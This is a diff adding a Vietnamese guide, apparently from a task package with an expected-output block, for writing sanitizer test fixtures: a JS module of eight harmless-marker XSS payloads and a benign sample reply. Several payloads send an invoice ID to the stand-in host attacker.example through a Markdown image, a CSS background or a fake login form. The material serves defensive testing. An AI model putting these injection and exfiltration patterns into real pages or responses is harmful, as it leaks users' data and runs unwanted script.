@@ -1,0 +1,39 @@
+## Mẫu thử vô hại nhưng để lại dấu vết
+
+Mỗi mẫu chỉ làm một trong hai việc quan sát được: gán `window.hit = 1`, hoặc gọi tới `attacker.example`, tên miền dành riêng cho ví dụ. Lưu thành `mau.mjs`:
+
+```js
+const OUT = "https://attacker.example";
+export const BAD = {
+  "ảnh Markdown": `![tóm tắt](${OUT}/p?d=HD-2231)`,
+  "thẻ script": `<script>window.hit = 1</script>`,
+  "img onerror": `<img src="/khong-co" onerror="window.hit = 1">`,
+  "svg onload": `<svg onload="window.hit = 1"></svg>`,
+  "iframe srcdoc":
+    `<iframe srcdoc="<script>parent.hit = 1</script>"></iframe>`,
+  "link javascript": `<a href="javascript:void(window.hit = 1)">Xem</a>`,
+  "nền CSS":
+    `<p style="background:url(${OUT}/css?d=HD-2231)">Xin chào</p>`,
+  "form giả": `<form action="${OUT}/f"><button>Đăng nhập</button></form>`,
+};
+export const GOOD = `# Tóm tắt
+
+> Khách hỏi về hóa đơn **HD-2231**.
+
+- Tổng: 480.000 đồng
+- [Chính sách](https://shop.example/doi-tra)
+
+![Logo](https://static.shop.example/logo.png)
+
+\`\`\`html
+<script>ví dụ</script>
+\`\`\``;
+```
+
+Mẫu tốt quan trọng ngang mẫu độc: thiếu nó, bộ lọc xóa sạch mọi thứ cũng được tính là an toàn. Đưa vào mọi định dạng sản phẩm cần; khối mã chứa chữ `<script>` phải hiện nguyên vẹn.
+
+<ExpectedOutput>
+
+Tệp `mau.mjs` có tám mẫu độc và một mẫu tốt giống phản hồi thật.
+
+</ExpectedOutput>
